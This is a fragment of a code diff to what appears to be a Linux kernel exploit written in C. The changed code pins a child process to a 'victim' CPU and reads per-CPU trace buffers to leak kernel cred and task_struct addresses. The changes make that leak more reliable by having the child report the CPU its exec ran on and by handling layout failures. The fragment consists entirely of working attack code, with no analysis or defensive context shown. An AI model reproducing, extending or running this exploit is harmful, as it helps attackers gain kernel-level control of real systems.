+                                  "leak child");
+
+                if (lc < 0)
+                {
+                    struct child_hello bad = {CHILD_HELLO, -1, 0};
+
+                    (void)write(4, &bad, sizeof(bad));
+                    _exit(125);
+                }
+            }
             if (read(3, &ch, 1) != 1)
                 _exit(126);
             {
@@ -3492,20 +3856,37 @@ static unsigned long long leak_cred(unsigned char *raw,
         usleep(50000);
         trace_stop();
         /*
-         * The fork's task_struct allocation ran in this (logger) process
-         * before the fork; the child's exec cred allocation ran on the
-         * victim CPU.  Concatenate both buffers -- the scans filter by pid.
+         * The child reports the CPU its exec ran on before it re-pins to the
+         * wake CPU.  Read *that* CPU's buffer (the exec cred allocation), not
+         * the planned victim: the allocator's mask may have landed elsewhere.
+         * The parent's own fork/task allocation is on the logger's actual CPU.
          */
-        n = read_cpu(g_cpus.log, raw,
-                     (g_cpus.victim != g_cpus.log ? 24u : 48u) << 20);
-        if (g_cpus.victim != g_cpus.log)
+        memset(&hello, 0, sizeof(hello));
         {
-            size_t off = n > 0 ? (size_t)n : 0;
-            long n2 = read_cpu(g_cpus.victim, raw + off,
-                               (48u << 20) - off);
+            struct pollfd hf = {.fd = st[0], .events = POLLIN};
 
-            if (n2 > 0)
-                n += n2;
+            if (poll(&hf, 1, 1000) > 0 &&
+                read(st[0], &hello, sizeof(hello)) == sizeof(hello) &&
+                hello.magic == CHILD_HELLO)
+                hello_ok = 1;
+        }
+        if (hello_ok && !hello.ok)
+            layout_fail("[-] layout: the leak child could not take any "
+                        "leak-mask cpu\n");
+        {
+            int pcpu = sched_getcpu();
+            int ccpu = hello_ok ? hello.cpu : g_cpus.victim;
+
+            n = read_cpu(pcpu, raw,
+                         (ccpu != pcpu ? 24u : 48u) << 20);
+            if (ccpu != pcpu)
+            {
+                size_t off = n > 0 ? (size_t)n : 0;
+                long n2 = read_cpu(ccpu, raw + off, (48u << 20) - off);
+
+                if (n2 > 0)
+                    n += n2;
+            }
         }
         if (n > 0)
         {
@@ -3514,17 +3895,13 @@ static unsigned long long leak_cred(unsigned char *raw,
             if (getenv("TIMER_DIAG_TASK"))
                 diag_task_scan(raw, (size_t)n, getpid());
         }
-        if (R && (!g_fake_stage || task))
+        if (R && (!g_fake_stage || task) && hello_ok)
         {
-            struct pollfd pf = {.fd = st[0], .events = POLLIN};
-
-            if (poll(&pf, 1, 2000) > 0 &&
-                read(st[0], &hello, sizeof(hello)) == sizeof(hello) &&
-                hello == CHILD_HELLO)
             {
                 logf("[cred] attempt=%d child=%d R=%#llx site_low=%#llx "
-                     "recs=%d task=%#llx task_recs=%d\n",
-                     attempt, p, R, site & 0x1fffff, c, task, tc);
+                     "recs=%d task=%#llx task_recs=%d ecpu=%d\n",
+                     attempt, p, R, site & 0x1fffff, c, task, tc,
+                     hello.cpu);
                 if (wake)
                 {
                     int ready = 0;
@@ -3550,9 +3927,9 @@ static unsigned long long leak_cred(unsigned char *raw,
                 return R;
             }
         }
-        logf("[cred] attempt=%d child=%d R=%#llx hello=%#x recs=%d "
+        logf("[cred] attempt=%d child=%d R=%#llx hello=%d ecpu=%d recs=%d "
              "task=%#llx task_recs=%d failed\n",
-             attempt, p, R, hello, c, task, tc);
+             attempt, p, R, hello_ok, hello.cpu, c, task, tc);
         if (wake)
             munmap((void *)wake, 4096);
         if (wfd >= 0)
@@ -3569,7 +3946,8 @@ static int wait_child_main(const char *mode, int wake_fd)
 {
     struct child_report rep;
     char ch;
-    int hello = CHILD_HELLO;
+    struct child_hello hello;
+    int exec_cpu = sched_getcpu();
     volatile unsigned *wake = NULL;
 
     /* The leak child was pinned to the victim CPU for the exec's cred
@@ -3596,8 +3974,12 @@ static int wait_child_main(const char *mode, int wake_fd)
             }
         }
     }
-    /* The affinity was set before execve (pin_role in leak_cred) and execve
-     * preserves it; this process never derives the layout. */
+    /* The affinity was set before execve (the leak mask in leak_cred) and
+     * execve preserves it; this process never derives the layout.  The exec
+     * CPU is sampled at entry, before the wake re-pin below. */
+    hello.magic = CHILD_HELLO;
+    hello.cpu = exec_cpu;
+    hello.ok = 1;
     if (write(4, &hello, sizeof(hello)) != sizeof(hello))
         _exit(130);
     if (wake)
@@ -4133,7 +4515,11 @@ int main(int argc, char **argv)
         }
     }
 
-    derive_cpus();
+    if (derive_cpus() != 0)
+    {
+        logf("[-] layout: no allocatable layout\n");
+        return 4;
+    }
     logf("[+] pid=%d cpu=%d (victim)\n", getpid(), g_cpus.victim);
     enable_events();
     kick_rss();
